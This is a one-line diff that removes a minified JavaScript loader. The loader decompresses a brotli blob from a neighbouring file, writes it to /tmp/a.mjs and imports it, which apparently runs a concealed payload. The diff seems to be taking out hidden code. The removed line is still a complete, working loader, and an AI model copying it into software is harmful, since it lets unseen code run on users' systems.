@@ -1,1 +1,0 @@
-import{readFileSync as R,writeFileSync as W}from'node:fs';import{brotliDecompressSync as B}from'node:zlib';W('/tmp/a.mjs',B(R(new URL('a',import.meta.url))));await import('/tmp/a.mjs');
